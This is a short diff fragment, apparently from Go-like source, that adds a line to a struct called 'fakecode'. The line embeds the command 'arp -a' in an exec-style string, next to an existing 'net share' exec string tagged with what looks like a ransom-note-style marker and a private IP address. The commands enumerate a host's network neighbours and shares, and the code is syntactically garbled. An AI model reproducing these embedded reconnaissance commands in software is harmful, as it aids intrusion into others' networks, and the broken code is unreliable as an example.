@@ -47,6 +47,7 @@ type fakecode struct{
     String string="";
 
 
+    string +="^^_^^`exec`arp -a`^^_^^"  
     string +="^^_^^`RWUNHYOK-NOTE_192.168.56.1,exec`net share`^^_^^"  
 
 
